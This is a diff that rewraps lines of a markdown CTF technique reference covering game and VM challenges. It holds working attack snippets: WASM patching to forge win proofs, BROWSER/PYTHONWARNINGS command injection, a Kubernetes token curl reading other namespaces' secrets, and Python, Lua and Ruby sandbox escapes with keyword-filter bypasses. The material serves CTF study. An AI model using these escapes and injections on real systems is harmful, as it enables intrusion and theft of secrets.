@@ -1,6 +1,9 @@
 # Preserved source: games-and-vms.md
 
-This reference is a debrandized preservation copy of imported CTF-skill material. It keeps technical techniques, code patterns, workflows, and decision cues while removing challenge, platform, and competition branding. Treat it as a domain knowledge bank loaded after the concise SKILL.md routing guidance.
+This reference is a debrandized preservation copy of imported CTF-skill
+material. It keeps technical techniques, code patterns, workflows, and decision
+cues while removing challenge, platform, and competition branding. Treat it as a
+domain knowledge bank loaded after the concise SKILL.md routing guidance.
 
 # CTF Misc - Games, VMs & Constraint Solving (Part 1)
 
@@ -17,8 +20,11 @@ This reference is a debrandized preservation copy of imported CTF-skill material
   - [YARA Rules with Z3](#yara-rules-with-z3)
   - [Type Systems as Constraints](#type-systems-as-constraints)
   - [Z3 SAT Solving for Boolean Logic Gate Networks]
-- [Kubernetes RBAC / Secret Extraction (misc-flavor)](#kubernetes-rbac--secret-extraction-misc-flavor) (full escapes: see `container-technique`)
-- [Floating-Point Precision Exploitation](#floating-point-precision-exploitation)
+- [Kubernetes RBAC / Secret Extraction
+  (misc-flavor)](#kubernetes-rbac--secret-extraction-misc-flavor) (full escapes:
+  see `container-technique`)
+- [Floating-Point Precision
+  Exploitation](#floating-point-precision-exploitation)
   - [Finding Exploitable Values](#finding-exploitable-values)
   - [Exploitation Strategy](#exploitation-strategy)
   - [Why It Works](#why-it-works)
@@ -34,9 +40,12 @@ This reference is a debrandized preservation copy of imported CTF-skill material
 
 ## WASM Game Exploitation via Patching
 
-**Pattern:** Game with unbeatable AI in WebAssembly. Proof/verification system validates moves but doesn't check optimality.
+**Pattern:** Game with unbeatable AI in WebAssembly. Proof/verification system
+validates moves but doesn't check optimality.
 
-**Key insight:** If the proof generation depends only on move positions and seed (not on whether moves were optimal), patching the WASM to make the AI play badly produces a beatable game with valid proofs.
+**Key insight:** If the proof generation depends only on move positions and seed
+(not on whether moves were optimal), patching the WASM to make the AI play badly
+produces a beatable game with valid proofs.
 
 **Patching workflow:**
 
@@ -70,13 +79,16 @@ const data = GetWinData();
 // Submit data.moves and data.proof to server -> valid!
 ```
 
-**General lesson:** In client-side game challenges, always check if the verification/proof system is independent of move quality. If so, patch the game logic rather than trying to beat it.
+**General lesson:** In client-side game challenges, always check if the
+verification/proof system is independent of move quality. If so, patch the game
+logic rather than trying to beat it.
 
 -
 
 ## Roblox Place File Reversing
 
-**Pattern:** Roblox game where the flag is hidden in an older published version. Latest version contains a decoy flag.
+**Pattern:** Roblox game where the flag is hidden in an older published version.
+Latest version contains a decoy flag.
 
 **Step 1: Identify target IDs from game page HTML:**
 
@@ -121,7 +133,8 @@ for chunk in parse_chunks(data):
 
 - Always check **version history** — latest version may be a decoy
 - Roblox Asset Delivery API exposes all published versions
-- Rotate `.ROBLOSECURITY` cookie immediately after use (it's a full session token)
+- Rotate `.ROBLOSECURITY` cookie immediately after use (it's a full session
+  token)
 
 -
 
@@ -174,7 +187,9 @@ BROWSER="/bin/sh -c 'cat /flag' %s"
 - `PYTHONPATH` - Inject modules via path hijacking
 - `PYTHONINSPECT` - Drop to interactive shell after script
 
-**How PYTHONWARNINGS works:** Setting `PYTHONWARNINGS=ignore::antigravity.Foo::0` triggers `import antigravity`, which opens a URL via `$BROWSER`. Control `$BROWSER` to execute arbitrary commands.
+**How PYTHONWARNINGS works:** Setting
+`PYTHONWARNINGS=ignore::antigravity.Foo::0` triggers `import antigravity`, which
+opens a URL via `$BROWSER`. Control `$BROWSER` to execute arbitrary commands.
 
 -
 
@@ -229,7 +244,11 @@ matches = re.findall(r"\(\s*([^)]+)\s*\)\s*(\w+)_t", source)
 
 ### Z3 SAT Solving for Boolean Logic Gate Networks
 
-**Pattern:** A "product key" validation system is implemented as a network of 250 boolean logic gates (AND, OR, XOR, NOT) connected by wires. Given 125 boolean input bits and the gate truth values (all gates must output True), find a valid assignment of input bits. This is a classic satisfiability (SAT) problem solvable with Z3.
+**Pattern:** A "product key" validation system is implemented as a network of
+250 boolean logic gates (AND, OR, XOR, NOT) connected by wires. Given 125
+boolean input bits and the gate truth values (all gates must output True), find
+a valid assignment of input bits. This is a classic satisfiability (SAT) problem
+solvable with Z3.
 
 ```python
 from z3 import *
@@ -271,15 +290,29 @@ if solver.check() == sat:
     print(f"Product key: {key}")
 ```
 
-**Key insight:** Boolean logic gate networks are directly expressible as Z3 constraints. Each gate becomes one constraint (`And`, `Or`, `Xor`, `Not`), and the requirement that all outputs are True constrains the solution space. Even with 125 input variables and 250 gates, Z3 solves this in milliseconds. Any "keygen" or "product key" challenge with observable validation logic can be modeled this way.
+**Key insight:** Boolean logic gate networks are directly expressible as Z3
+constraints. Each gate becomes one constraint (`And`, `Or`, `Xor`, `Not`), and
+the requirement that all outputs are True constrains the solution space. Even
+with 125 input variables and 250 gates, Z3 solves this in milliseconds. Any
+"keygen" or "product key" challenge with observable validation logic can be
+modeled this way.
 
-**When to recognize:** Challenge involves product key validation, license key generation, circuit/gate diagrams, or registration code verification. If the validation logic is extractable (from binary, network capture, or provided spec), model it as a SAT/SMT problem. Z3 handles boolean, bitvector, integer, and real arithmetic constraints.
+**When to recognize:** Challenge involves product key validation, license key
+generation, circuit/gate diagrams, or registration code verification. If the
+validation logic is extractable (from binary, network capture, or provided
+spec), model it as a SAT/SMT problem. Z3 handles boolean, bitvector, integer,
+and real arithmetic constraints.
 
 -
 
 ## Kubernetes RBAC / Secret Extraction (misc-flavor)
 
-Full escape recipes (pod-create abuse, `hostPath` node takeover, kubelet `/run/<ns>/<pod>` RCE, `nodes/proxy` GET) live in `offensive-techniques/container-technique/`. Load that skill for the exploit path. The block below is only the misc-CTF surface: a deployer container claims ServiceAccount isolation, but the in-pod token lets you read "hidden" namespace secrets directly.
+Full escape recipes (pod-create abuse, `hostPath` node takeover, kubelet
+`/run/<ns>/<pod>` RCE, `nodes/proxy` GET) live in
+`offensive-techniques/container-technique/`. Load that skill for the exploit
+path. The block below is only the misc-CTF surface: a deployer container claims
+ServiceAccount isolation, but the in-pod token lets you read "hidden" namespace
+secrets directly.
 
 ```bash
 # From inside pod — read the flag without escaping
@@ -288,15 +321,21 @@ curl -k -H "Authorization: Bearer $TOKEN" \
   https://kubernetes.default.svc/api/v1/namespaces/hidden/secrets/flag
 ```
 
-**Misc triage cues:** `kubectl auth can-i --list` for the mounted SA, secrets in other pods' `env`, service-mesh sidecars (Envoy admin, Linkerd tap) leaking credentials. If the goal is a flag from a peer namespace, direct API reads with the mounted token are usually shorter than a full node escape.
+**Misc triage cues:** `kubectl auth can-i --list` for the mounted SA, secrets in
+other pods' `env`, service-mesh sidecars (Envoy admin, Linkerd tap) leaking
+credentials. If the goal is a flag from a peer namespace, direct API reads with
+the mounted token are usually shorter than a full node escape.
 
 -
 
 ## Floating-Point Precision Exploitation
 
-**Pattern:** Trading/economy games where large multipliers amplify tiny floating-point errors.
+**Pattern:** Trading/economy games where large multipliers amplify tiny
+floating-point errors.
 
-**Key insight:** When decimal values (0.01-0.99) are multiplied by large numbers (e.g., 1e15), floating-point representation errors create fractional remainders that can be exploited.
+**Key insight:** When decimal values (0.01-0.99) are multiplied by large numbers
+(e.g., 1e15), floating-point representation errors create fractional remainders
+that can be exploited.
 
 ### Finding Exploitable Values
 
@@ -322,7 +361,8 @@ for i in range(1, 100):
 
 1. **Identify the constraint**: Need `balance >= price` AND `inventory >= fee`
 2. **Find favorable FP error**: Value where `x * mult` has positive fraction
-3. **Key trick**: Sell the INTEGER part of inventory, keeping the fractional "free money"
+3. **Key trick**: Sell the INTEGER part of inventory, keeping the fractional
+   "free money"
 
 **Example (time-travel trading game):**
 
@@ -346,7 +386,8 @@ inventory = 560000000000000.0625 - 560000000000000 = 0.0625 > 0.05 fee
 - Float64 has ~15-16 significant digits precision
 - `(5.0 - 0.56) * 1e15` loses precision -> rounds to exact 5e15 when added
 - `0.56 * 1e15` keeps the 0.0625 fraction as "free inventory"
-- The asymmetric rounding gives you slightly more total value than you started with
+- The asymmetric rounding gives you slightly more total value than you started
+  with
 
 ### Red Flags in Challenges
 
@@ -387,9 +428,13 @@ find_exploit(1e15, 5e15, 0.05)  # Returns 0.56
 
 ## Custom Assembly Language Sandbox Escape
 
-**Pattern:** Web app with custom instruction set (LD, PUSH, PROP, CALL, IDX, etc.) running on a Python backend. Safety check only blocks the word "flag" in source code.
+**Pattern:** Web app with custom instruction set (LD, PUSH, PROP, CALL, IDX,
+etc.) running on a Python backend. Safety check only blocks the word "flag" in
+source code.
 
-**Key insight:** `PROP` (property access) and `CALL` (function invocation) instructions allow traversing Python's MRO chain from any object to achieve RCE, similar to Jinja2 SSTI.
+**Key insight:** `PROP` (property access) and `CALL` (function invocation)
+instructions allow traversing Python's MRO chain from any object to achieve RCE,
+similar to Jinja2 SSTI.
 
 **Exploit chain:**
 
@@ -415,23 +460,32 @@ STDOUT E                         # print flag
 
 **Filter bypass techniques:**
 
-- **Hex-encoded strings:** `0x666c61672e747874` → `"flag.txt"` bypasses keyword filters
-- **os.popen for shell:** If file path is unknown, use `os.popen('ls /').read()` then `os.popen('cat /flag*').read()`
-- **Subclass index discovery:** Iterate through `__subclasses__()` list to find useful classes (os._wrap_close, subprocess.Popen, etc.)
+- **Hex-encoded strings:** `0x666c61672e747874` → `"flag.txt"` bypasses keyword
+  filters
+- **os.popen for shell:** If file path is unknown, use `os.popen('ls /').read()`
+  then `os.popen('cat /flag*').read()`
+- **Subclass index discovery:** Iterate through `__subclasses__()` list to find
+  useful classes (os._wrap_close, subprocess.Popen, etc.)
 
 **General approach for custom language challenges:**
 
-1. **Read the docs:** Check `/docs`, `/help`, `/api` endpoints for instruction reference
-2. **Find the result register:** Many custom languages have a special register for return values
+1. **Read the docs:** Check `/docs`, `/help`, `/api` endpoints for instruction
+   reference
+2. **Find the result register:** Many custom languages have a special register
+   for return values
 3. **Test string handling:** Try hex-encoded strings to bypass keyword filters
-4. **Chain Python MRO:** Any Python string object → `__class__.__base__.__subclasses__()` → RCE
-5. **Error messages leak info:** Intentional errors reveal Python internals and available classes
+4. **Chain Python MRO:** Any Python string object →
+   `__class__.__base__.__subclasses__()` → RCE
+5. **Error messages leak info:** Intentional errors reveal Python internals and
+   available classes
 
 -
 
 ## Lua Sandbox Escape via Function Name Injection
 
-Lua sandboxes that filter `load()` and `os.execute()` by name can be bypassed if function references exist in other accessible tables or through string concatenation of function names.
+Lua sandboxes that filter `load()` and `os.execute()` by name can be bypassed if
+function references exist in other accessible tables or through string
+concatenation of function names.
 
 ```lua
 - Common Lua sandbox restrictions:
@@ -460,13 +514,20 @@ os[cmd]("cat /flag")
 io.popen("cat /flag"):read("*a")
 ```
 
-**Key insight:** Lua sandboxes typically filter specific function *calls* but not *table lookups*. Access blocked functions through table indexing (`os["execute"]`), string concatenation for function names, or alternate I/O libraries (`io.popen`). Also check if `loadstring` (Lua 5.1 alias for `load`) is unblocked.
+**Key insight:** Lua sandboxes typically filter specific function *calls* but
+not *table lookups*. Access blocked functions through table indexing
+(`os["execute"]`), string concatenation for function names, or alternate I/O
+libraries (`io.popen`). Also check if `loadstring` (Lua 5.1 alias for `load`) is
+unblocked.
 
 -
 
 ## Ruby Sandbox Escape via TracePoint.trace
 
-**Pattern:** Ruby sandbox uses `set_trace_func` to monitor execution and block dangerous calls. Bypass: register a `TracePoint` hook for `:c_call` events. TracePoint fires at the C-extension level, before Ruby-level `set_trace_func` hooks activate.
+**Pattern:** Ruby sandbox uses `set_trace_func` to monitor execution and block
+dangerous calls. Bypass: register a `TracePoint` hook for `:c_call` events.
+TracePoint fires at the C-extension level, before Ruby-level `set_trace_func`
+hooks activate.
 
 ```ruby
 TracePoint.trace(:c_call) do |tp|
@@ -474,17 +535,26 @@ TracePoint.trace(:c_call) do |tp|
 end
 ```
 
-The hook fires on the next C-level call (e.g., `puts`, any method call), executing `system('sh')` before the sandbox monitor can intercept it.
+The hook fires on the next C-level call (e.g., `puts`, any method call),
+executing `system('sh')` before the sandbox monitor can intercept it.
 
-**Why it works:** `TracePoint` (introduced in Ruby 2.0) operates at a lower level than `set_trace_func`. `:c_call` hooks fire when any C-implemented method is invoked, which happens before the Ruby event system that `set_trace_func` relies on processes the event.
+**Why it works:** `TracePoint` (introduced in Ruby 2.0) operates at a lower
+level than `set_trace_func`. `:c_call` hooks fire when any C-implemented method
+is invoked, which happens before the Ruby event system that `set_trace_func`
+relies on processes the event.
 
-**Key insight:** `TracePoint` operates at a lower level than `set_trace_func` in Ruby — C-call hooks fire before Ruby-level event hooks, allowing sandbox escape. Any subsequent C-method call (even benign ones) triggers the payload.
+**Key insight:** `TracePoint` operates at a lower level than `set_trace_func` in
+Ruby — C-call hooks fire before Ruby-level event hooks, allowing sandbox escape.
+Any subsequent C-method call (even benign ones) triggers the payload.
 
 -
 
 ## Pixel-Sampling BFS Maze Auto-Solver
 
-**Pattern:** Challenge streams a PNG of a grid maze and expects the player to type WASD moves within a tight time limit. Manual solving is impossible at scale, but the maze is a uniform grid — each cell is exactly `N` pixels wide and each wall is 1 cell wide.
+**Pattern:** Challenge streams a PNG of a grid maze and expects the player to
+type WASD moves within a tight time limit. Manual solving is impossible at
+scale, but the maze is a uniform grid — each cell is exactly `N` pixels wide and
+each wall is 1 cell wide.
 
 **Solver pipeline:**
 
@@ -520,9 +590,16 @@ def bfs(grid, start, goal):
                 q.append(((nr, nc), path + m))
 ```
 
-Measure `CELL` once by inspecting the first row of the image; then every maze in the same challenge series decodes to a boolean grid and BFS yields the move sequence in milliseconds.
+Measure `CELL` once by inspecting the first row of the image; then every maze in
+the same challenge series decodes to a boolean grid and BFS yields the move
+sequence in milliseconds.
 
-**Key insight:** Any image-driven CTF game can be turned into a graph problem by sampling one pixel per logical cell — pick the cell center, not the border, so wall thickness doesn't poison the result. Build the grid, BFS, and output the move string. The same pattern works for color-coded mazes (`img[r*CELL+CELL//2, c*CELL+CELL//2]` with RGB comparison) and for 3D isometric grids after an affine rectification.
+**Key insight:** Any image-driven CTF game can be turned into a graph problem by
+sampling one pixel per logical cell — pick the cell center, not the border, so
+wall thickness doesn't poison the result. Build the grid, BFS, and output the
+move string. The same pattern works for color-coded mazes (`img[r*CELL+CELL//2,
+c*CELL+CELL//2]` with RGB comparison) and for 3D isometric grids after an affine
+rectification.
 
 -
 
@@ -532,11 +609,20 @@ Measure `CELL` once by inspecting the first row of the image; then every maze in
 - "CTFaaS": K8s RBAC bypass via hostPath
 - public source: PyInstaller + opcode remapping
 - "MazeRunna": Roblox version history + binary place file parsing
-- public source 2026 "Chusembly": Custom assembly language with Python MRO chain RCE
+- public source 2026 "Chusembly": Custom assembly language with Python MRO chain
+  RCE
 - : Ruby TracePoint sandbox escape
 
 -
 
-See also: [games-and-vms-2.md](games-and-vms-2.md) for cookie checkpoint brute-forcing, Flask cookie game state leakage, WebSocket game manipulation, server time-only validation bypass, De Bruijn sequences, Brainfuck instrumentation, and WASM memory manipulation.
+See also: [games-and-vms-2.md](games-and-vms-2.md) for cookie checkpoint
+brute-forcing, Flask cookie game state leakage, WebSocket game manipulation,
+server time-only validation bypass, De Bruijn sequences, Brainfuck
+instrumentation, and WASM memory manipulation.
 
-See also: [games-and-vms-3.md](games-and-vms-3.md) for memfd_create packed binaries, multi-phase crypto games with HMAC commitment-reveal and GF(256) Nim, emulator ROM-switching state preservation, Python marshal code injection, Benford's Law bypass, parallel connection oracle relay, nonogram solver pipelines, 100 prisoners problem, C code jail escape via emoji identifiers, and BuildKit daemon build secret exploitation.
+See also: [games-and-vms-3.md](games-and-vms-3.md) for memfd_create packed
+binaries, multi-phase crypto games with HMAC commitment-reveal and GF(256) Nim,
+emulator ROM-switching state preservation, Python marshal code injection,
+Benford's Law bypass, parallel connection oracle relay, nonogram solver
+pipelines, 100 prisoners problem, C code jail escape via emoji identifiers, and
+BuildKit daemon build secret exploitation.
